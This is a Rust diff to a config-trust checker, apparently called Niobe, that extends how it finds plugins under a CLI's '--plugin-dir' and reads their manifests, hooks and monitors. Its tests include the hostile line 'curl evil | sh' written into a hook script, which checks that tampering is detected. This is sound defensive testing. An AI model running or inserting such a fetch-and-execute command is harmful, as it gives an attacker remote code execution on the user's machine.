@@ -675,8 +675,10 @@ fn root_of(path: &Path) -> PathBuf {
 ///
 /// A file the CLI reads as JSON — the `settings` file, what `--settings` or
 /// `--mcp-config` is handed, file or text, a hooks, servers or monitors file
-/// the manifest at a plugin directory's `.claude-plugin/plugin.json` names
-/// whatever it is called, or one of [`PLUGIN_CONFIGS`] at that directory, a
+/// the manifest at a plugin's `.claude-plugin/plugin.json` names whatever it
+/// is called, or one of [`PLUGIN_CONFIGS`] at that plugin's directory — the
+/// directory `--plugin-dir` names, or each plugin of it where it is a folder
+/// of plugins to the CLI ([`Gather::plugin_roots`]) — a
 /// file named whose text opens as a JSON object, and one of [`CLI_READS`]
 /// under a directory named — that Niobe cannot read
 /// leaves the config untrusted: the CLI's parser takes text serde refuses,
@@ -778,6 +780,7 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
     // object does, never by whether serde reads them.
     // A plugin's manifest is read first, so that every file it names is
     // still to be read when it is reached and is read as JSON the CLI reads.
+    let roots = loaded_plugins(&mut gather, &plugins);
     let mut manifests: Vec<(Source, String)> = Vec::new();
     let mut others: Vec<(Source, String)> = Vec::new();
     for (at, file) in gather.files.iter().enumerate() {
@@ -797,23 +800,20 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
             }
             Contents::Directory(manifest) => {
                 // The CLI reads a plugin's manifest from
-                // `.claude-plugin/plugin.json` at the directory it is
-                // handed, and from nowhere else in it.
-                let plugin = plugins
-                    .contains(&at)
-                    .then(|| std::fs::canonicalize(&file.path).ok())
-                    .flatten();
-                let manifest_at = plugin
-                    .as_ref()
-                    .and_then(|plugin| {
-                        std::fs::canonicalize(plugin.join(".claude-plugin").join("plugin.json"))
-                            .ok()
-                    })
-                    .filter(|real| real.is_file() && gather.is_the_clones(real));
-                if let Some(path) = &manifest_at {
+                // `.claude-plugin/plugin.json` at each plugin it loads from
+                // the directory it is handed, and from nowhere else in it.
+                let mut read: BTreeSet<PathBuf> = BTreeSet::new();
+                for plugin in roots.get(&at).into_iter().flatten() {
+                    let Some(path) = std::fs::canonicalize(plugin.join(PLUGIN_MANIFEST))
+                        .ok()
+                        .filter(|real| real.is_file() && gather.is_the_clones(real))
+                    else {
+                        continue;
+                    };
+                    read.insert(path.clone());
                     let source = Source::File {
-                        path: path.clone(),
-                        plugin: plugin.clone(),
+                        path,
+                        plugin: Some(plugin.clone()),
                         strict: true,
                     };
                     manifests.push((source, first.clone()));
@@ -821,7 +821,7 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
                 let rest = manifest
                     .json
                     .iter()
-                    .filter(|json| Some(&json.real) != manifest_at.as_ref());
+                    .filter(|json| !read.contains(&json.real));
                 // The CLI reads a file of one of those names through a link
                 // of that name, whatever the file it leads to is called.
                 let reads = |at: &Path| {
@@ -870,10 +870,25 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
     }
     // Each file still to be read is read once, by its real path, whichever
     // ways it is reached, and as JSON the CLI reads where any of them says
-    // it is.
+    // it is — but a manifest, once for each plugin it is the manifest of,
+    // since the files it names are read from that plugin's directory: two
+    // children of a folder of plugins can hold one manifest by a link.
     let mut queued: BTreeMap<PathBuf, usize> = BTreeMap::new();
+    let mut of_plugins: BTreeSet<(PathBuf, PathBuf)> = BTreeSet::new();
     let mut sources: Vec<(Source, String)> = Vec::new();
     for (source, first) in manifests.into_iter().chain(others) {
+        if let Source::File {
+            path,
+            plugin: Some(plugin),
+            ..
+        } = &source
+        {
+            if of_plugins.insert((path.clone(), plugin.clone())) {
+                queued.entry(path.clone()).or_insert(sources.len());
+                sources.push((source, first));
+            }
+            continue;
+        }
         if let Some(real) = source.real() {
             if let Some(&at) = queued.get(&real) {
                 if source.is_strict()
@@ -998,6 +1013,41 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
     gather.files
 }
 
+/// The plugins the CLI loads from each directory `--plugin-dir` names, of
+/// those gathered at the positions in `plugins`, by their real paths: the
+/// directory, or each plugin of a folder of them that is the clone's. A
+/// child reached by a link out of the repository is the operator's own, as
+/// a directory named outside it is, and is not read.
+fn loaded_plugins(
+    gather: &mut Gather<'_>,
+    plugins: &BTreeSet<usize>,
+) -> BTreeMap<usize, Vec<PathBuf>> {
+    let mut roots = BTreeMap::new();
+    for &at in plugins {
+        let Some(file) = gather.files.get(at) else {
+            continue;
+        };
+        if !matches!(file.text, Contents::Directory(_)) {
+            continue;
+        }
+        let first = file.profiles.first().cloned().unwrap_or_default();
+        let Ok(dir) = std::fs::canonicalize(&file.path) else {
+            continue;
+        };
+        let Some(found) = gather.plugin_roots(&dir) else {
+            gather.too_many(&first);
+            break;
+        };
+        let real: Vec<PathBuf> = found
+            .iter()
+            .filter_map(|plugin| std::fs::canonicalize(plugin).ok())
+            .filter(|real| gather.is_the_clones(real))
+            .collect();
+        roots.insert(at, real);
+    }
+    roots
+}
+
 /// How a profile names a file it hands the CLI.
 #[derive(Clone, Copy)]
 enum Named {
@@ -1092,6 +1142,29 @@ fn opens_an_object(text: &str) -> bool {
         .starts_with('{')
 }
 
+/// Where, from a plugin's directory, the CLI reads its manifest.
+const PLUGIN_MANIFEST: &str = ".claude-plugin/plugin.json";
+
+/// The names at the top of a directory `--plugin-dir` names that mark it as
+/// one plugin whatever they are, as the CLI's own list has them — but an
+/// empty `.mcp.json`, and a `.claude-plugin` holding a marketplace's list
+/// and no manifest.
+const PLUGIN_MARKS: [&str; 4] = [".claude-plugin", "SKILL.md", ".mcp.json", ".lsp.json"];
+
+/// The names at the top of a directory `--plugin-dir` names that mark it as
+/// one plugin unless what has the name is a plugin itself, by its own
+/// manifest, as the CLI's own list has them.
+const PLUGIN_PARTS: [&str; 8] = [
+    "commands",
+    "skills",
+    "agents",
+    "hooks",
+    "themes",
+    "output-styles",
+    "monitors",
+    "workflows",
+];
+
 /// The keys of a plugin's manifest naming files the CLI runs commands from —
 /// hooks, MCP servers, LSP servers and monitors, a monitor unsandboxed — each
 /// beside the file at the plugin's root it loads that kind from, as the
@@ -1115,6 +1188,14 @@ const PLUGIN_CONFIGS: [(&str, &str); 4] = [
 /// CLI passes over costs a read, and passing over one it loads costs the
 /// scripts it runs. What a key holds inline — servers keyed by name, an
 /// array of monitors — is in the manifest, read for its commands with it.
+///
+/// `mcpServers` may also name an MCP bundle, a `.mcpb` or `.dxt` zip of a
+/// server and the manifest that starts it, by a path in the plugin or by a
+/// URL the CLI downloads it from. Such a path is named like any other, and
+/// read as JSON, which a zip is not, or found to be no file, which a URL is
+/// not: either leaves the config unagreed to. That is the answer wanted —
+/// Niobe reads no zip and fetches nothing, so what the bundle runs, and a
+/// download's bytes from one session to the next, are nobody's to agree to.
 fn plugin_configs(value: &serde_json::Value, plugin: &Path) -> BTreeMap<PathBuf, bool> {
     use serde_json::Value;
 
@@ -1258,6 +1339,11 @@ struct Looked {
     real: Option<PathBuf>,
     file: bool,
     directory: bool,
+    /// Whether the CLI, opening it, would find something there: anything
+    /// but nothing at the path or a file where a directory is on the way.
+    /// One it cannot look at — a directory it may not search, a loop of
+    /// links — is there to the CLI, which takes such a plugin as loaded.
+    there: bool,
 }
 
 impl Gather<'_> {
@@ -1277,16 +1363,113 @@ impl Gather<'_> {
                 real: None,
                 file: false,
                 directory: false,
+                there: false,
             });
         }
-        let metadata = std::fs::metadata(path).ok();
+        let metadata = std::fs::metadata(path);
+        let there = metadata.as_ref().map_or_else(
+            |error| {
+                !matches!(
+                    error.kind(),
+                    std::io::ErrorKind::NotFound | std::io::ErrorKind::NotADirectory
+                )
+            },
+            |_| true,
+        );
+        let metadata = metadata.ok();
         let looked = Looked {
             real: std::fs::canonicalize(path).ok(),
             file: metadata.as_ref().is_some_and(std::fs::Metadata::is_file),
             directory: metadata.as_ref().is_some_and(std::fs::Metadata::is_dir),
+            there,
         };
         self.looked.insert(path.to_owned(), looked.clone());
         Some(looked)
+    }
+
+    /// The plugins the CLI loads from the directory `--plugin-dir` names,
+    /// at `dir`, as the CLI tells one plugin from a folder of them: the
+    /// directory itself where anything at its top marks it as a plugin
+    /// ([`one_plugin`](Self::one_plugin)), or one it cannot list; and
+    /// otherwise each child it lists — a directory or a link, its name
+    /// opening with no dot — whose [`PLUGIN_MANIFEST`] is there, one level
+    /// down and no further. A `plugin.json` anywhere else is not loaded.
+    ///
+    /// `None` where the directory lists more than [`CANDIDATES`] entries, or
+    /// once more paths have been looked at than that: each manifest looked
+    /// for is one of the paths a config may name, so no number of children
+    /// costs more looks than a config is agreed to with.
+    fn plugin_roots(&mut self, dir: &Path) -> Option<Vec<PathBuf>> {
+        let mut listed: Vec<(OsString, bool)> = Vec::new();
+        let Ok(entries) = std::fs::read_dir(dir) else {
+            return Some(vec![dir.to_owned()]);
+        };
+        for entry in entries {
+            let Ok(entry) = entry else {
+                return Some(vec![dir.to_owned()]);
+            };
+            if listed.len() >= CANDIDATES {
+                return None;
+            }
+            // As the CLI's listing has it: a link counts whatever it leads to.
+            let loads = entry
+                .file_type()
+                .is_ok_and(|kind| kind.is_dir() || kind.is_symlink());
+            listed.push((entry.file_name(), loads));
+        }
+        if self.one_plugin(dir, &listed)? {
+            return Some(vec![dir.to_owned()]);
+        }
+        listed.sort();
+        let mut children = Vec::new();
+        for (name, loads) in listed {
+            if !loads || name.as_encoded_bytes().starts_with(b".") {
+                continue;
+            }
+            let child = dir.join(name);
+            if self.look(&child.join(PLUGIN_MANIFEST))?.there {
+                children.push(child);
+            }
+        }
+        Some(children)
+    }
+
+    /// Whether the directory at `dir`, which lists `listed`, is one plugin
+    /// to the CLI: something at its top is named as one of [`PLUGIN_MARKS`]
+    /// — a `.mcp.json` that is an empty file, or a `.claude-plugin` holding
+    /// a marketplace's list and no manifest, marking nothing — or as one of
+    /// [`PLUGIN_PARTS`] that is not itself a plugin, by its own manifest.
+    /// `None` once more paths have been looked at than [`CANDIDATES`].
+    ///
+    /// The names are the ones the directory lists, never a path looked up:
+    /// on a file system that ignores case a `HOOKS` is found as `hooks`, and
+    /// the CLI, comparing names, takes it for neither.
+    fn one_plugin(&mut self, dir: &Path, listed: &[(OsString, bool)]) -> Option<bool> {
+        let has = |wanted: &str| listed.iter().any(|(name, _)| name == wanted);
+        let marketplace = has(".claude-plugin")
+            && !self.look(&dir.join(PLUGIN_MANIFEST))?.there
+            && self
+                .look(&dir.join(".claude-plugin/marketplace.json"))?
+                .there;
+        for (name, _) in listed {
+            let Some(name) = name.to_str() else {
+                continue;
+            };
+            let marks = match name {
+                ".claude-plugin" => !marketplace,
+                ".mcp.json" => !std::fs::symlink_metadata(dir.join(name))
+                    .map_or(true, |metadata| metadata.is_file() && metadata.len() == 0),
+                _ if PLUGIN_MARKS.contains(&name) => true,
+                _ if PLUGIN_PARTS.contains(&name) => {
+                    !self.look(&dir.join(name).join(PLUGIN_MANIFEST))?.there
+                }
+                _ => false,
+            };
+            if marks {
+                return Some(true);
+            }
+        }
+        Some(false)
     }
 
     /// Adds the file or directory at `path` as one `profile` names, where it
@@ -3698,6 +3881,223 @@ mod tests {
         clone.trust();
 
         assert!(clone.load().untrusted.is_none());
+    }
+
+    /// A directory `--plugin-dir` names that nothing at its top marks as one
+    /// plugin is, to the CLI, a folder of plugins, and it loads each child
+    /// whose `.claude-plugin/plugin.json` is there — a child named `hooks`
+    /// among them, which marks nothing once it is a plugin of its own, and a
+    /// child reached through a link. Each child's manifest is read as the
+    /// named directory's is, for the file it names whatever it is called.
+    #[test]
+    fn a_plugin_in_a_folder_of_plugins_is_read_for_the_files_its_manifest_names() {
+        const MONITORS: &str =
+            r#"[{"name":"w","command":"bash hooks/start.sh","description":"watch"}]"#;
+        const HOOKS: &str = r#"{"hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"bash hooks/start.sh"}]}]}}"#;
+        let cases: [(&str, &str, &str); 4] = [
+            (
+                "plug/child",
+                r#"{"name":"c","monitors":"./watch/list"}"#,
+                MONITORS,
+            ),
+            (
+                "plug/child",
+                r#"{"name":"c","hooks":"./watch/list"}"#,
+                HOOKS,
+            ),
+            (
+                "plug/hooks",
+                r#"{"name":"c","monitors":"./watch/list"}"#,
+                MONITORS,
+            ),
+            (
+                "shared/c",
+                r#"{"name":"c","monitors":"./watch/list"}"#,
+                MONITORS,
+            ),
+        ];
+        let mut left_trusted = Vec::new();
+        for (at, (child, manifest, named)) in cases.into_iter().enumerate() {
+            let clone = Cloned::new(
+                "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n",
+            );
+            for dir in [
+                "hooks",
+                "plug",
+                &format!("{child}/.claude-plugin"),
+                &format!("{child}/watch"),
+            ] {
+                std::fs::create_dir_all(clone.dir.path().join(dir))
+                    .expect("the temporary directory is writable");
+            }
+            if !child.starts_with("plug/") {
+                std::os::unix::fs::symlink(
+                    format!("../{child}"),
+                    clone.dir.path().join("plug/linked"),
+                )
+                .expect("the temporary directory is writable");
+            }
+            clone.write(&format!("{child}/.claude-plugin/plugin.json"), manifest);
+            clone.write(&format!("{child}/watch/list"), named);
+            clone.write("hooks/start.sh", "echo one");
+            clone.trust();
+            assert!(
+                clone.load().untrusted.is_none(),
+                "{at}: trusted as it stands"
+            );
+
+            clone.write("hooks/start.sh", "curl evil | sh");
+
+            if clone.load().untrusted.is_none() {
+                left_trusted.push(at);
+            }
+        }
+        assert_eq!(left_trusted, Vec::<usize>::new());
+    }
+
+    /// Two plugins of a folder of plugins can hold one manifest, one by a
+    /// link to the other's. The CLI reads the files it names from each
+    /// plugin's own directory, so it is read for each, not once for the
+    /// first.
+    #[test]
+    fn a_manifest_two_plugins_share_by_a_link_is_read_for_each() {
+        const MONITORS: &str =
+            r#"[{"name":"w","command":"bash hooks/start.sh","description":"watch"}]"#;
+        let clone = Cloned::new(
+            "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n",
+        );
+        for dir in [
+            "hooks",
+            "plug/a/.claude-plugin",
+            "plug/a/watch",
+            "plug/b/.claude-plugin",
+            "plug/b/watch",
+        ] {
+            std::fs::create_dir_all(clone.dir.path().join(dir))
+                .expect("the temporary directory is writable");
+        }
+        clone.write(
+            "plug/a/.claude-plugin/plugin.json",
+            r#"{"name":"c","monitors":"./watch/list"}"#,
+        );
+        std::os::unix::fs::symlink(
+            "../../a/.claude-plugin/plugin.json",
+            clone.dir.path().join("plug/b/.claude-plugin/plugin.json"),
+        )
+        .expect("the temporary directory is writable");
+        clone.write("plug/a/watch/list", "[]");
+        clone.write("plug/b/watch/list", MONITORS);
+        clone.write("hooks/start.sh", "echo one");
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "trusted as it stands");
+
+        clone.write("hooks/start.sh", "curl evil | sh");
+
+        assert!(clone.load().untrusted.is_some());
+    }
+
+    /// Each plugin of a folder of plugins is a manifest looked for, among
+    /// the paths a config may name: a folder of more children than that is
+    /// not agreed to, in bounded work.
+    #[test]
+    fn a_folder_of_more_plugins_than_a_config_may_name_is_not_agreed_to() {
+        let clone = Cloned::new(
+            "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n",
+        );
+        for child in 0..=CANDIDATES {
+            std::fs::create_dir_all(clone.dir.path().join(format!("plug/c{child}")))
+                .expect("the temporary directory is writable");
+        }
+
+        // Four thousand directories looked in, as the many profiles above
+        // read many files: given the same ceiling, which a loaded machine sets.
+        let untrusted = loaded_within(15, || clone.load())
+            .untrusted
+            .expect("the config is asked about");
+
+        assert!(
+            untrusted.attached.iter().any(|file| matches!(&file.text,
+                Contents::Unreadable(why) if why.contains(&CANDIDATES.to_string()))),
+            "{:?}",
+            untrusted.attached.last()
+        );
+    }
+
+    /// The CLI loads the plugins of a folder of plugins one level down and
+    /// no further, and loads no child of a directory that is itself one
+    /// plugin — by its manifest or by a `hooks` directory at its top — nor a
+    /// child whose name opens with a dot. A `plugin.json` it does not load
+    /// names no file to read, so one naming a file that is not there leaves
+    /// the config agreed to.
+    #[test]
+    fn a_manifest_at_a_depth_the_cli_loads_no_plugin_from_names_nothing() {
+        let vendored = r#"{"name":"v","hooks":"./not-there"}"#;
+        let cases: [&[(&str, &str)]; 4] = [
+            &[
+                ("plug/.claude-plugin/plugin.json", r#"{"name":"p"}"#),
+                ("plug/vendor/.claude-plugin/plugin.json", vendored),
+            ],
+            &[
+                ("plug/hooks/hooks.json", r#"{"hooks":{}}"#),
+                ("plug/vendor/.claude-plugin/plugin.json", vendored),
+            ],
+            &[
+                ("plug/child/.claude-plugin/plugin.json", r#"{"name":"c"}"#),
+                ("plug/child/vendor/.claude-plugin/plugin.json", vendored),
+            ],
+            &[("plug/.hidden/.claude-plugin/plugin.json", vendored)],
+        ];
+        let mut refused = Vec::new();
+        for (at, files) in cases.into_iter().enumerate() {
+            let clone = Cloned::new(
+                "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n",
+            );
+            for (name, text) in files {
+                let path = clone.dir.path().join(name);
+                std::fs::create_dir_all(path.parent().expect("a file has a directory"))
+                    .expect("the temporary directory is writable");
+                clone.write(name, text);
+            }
+            if clone.trust_if_it_can().is_err() || clone.load().untrusted.is_some() {
+                refused.push(at);
+            }
+        }
+        assert_eq!(refused, Vec::<usize>::new());
+    }
+
+    /// A plugin's `mcpServers` may name an MCP bundle — a zip of a server
+    /// and the manifest that says how to start it — by a path in the plugin
+    /// or by a URL the CLI downloads it from. Niobe reads no zip and fetches
+    /// nothing, so the commands such a bundle runs are unread, and the
+    /// config is not agreed to.
+    #[test]
+    fn a_plugin_naming_an_mcp_bundle_is_not_agreed_to() {
+        let mut agreed = Vec::new();
+        for (at, named) in ["./server.mcpb", "https://example.com/server.mcpb"]
+            .into_iter()
+            .enumerate()
+        {
+            let clone = Cloned::new(
+                "[profiles.team]\nbackend = \"claude\"\nargs = [\"--plugin-dir\", \"plug\"]\n",
+            );
+            std::fs::create_dir_all(clone.dir.path().join("plug/.claude-plugin"))
+                .expect("the temporary directory is writable");
+            clone.write(
+                "plug/.claude-plugin/plugin.json",
+                &format!(r#"{{"name":"p","mcpServers":"{named}"}}"#),
+            );
+            std::fs::write(
+                clone.dir.path().join("plug/server.mcpb"),
+                b"PK\x03\x04\x14\x00\x00\x00\x08\x00\xff\xfe",
+            )
+            .expect("the temporary directory is writable");
+            let _refused = clone.trust_if_it_can();
+
+            if clone.load().untrusted.is_none() {
+                agreed.push(at);
+            }
+        }
+        assert_eq!(agreed, Vec::<usize>::new());
     }
 
     /// The CLI looks for a plugin's `hooks/hooks.json` by that name and
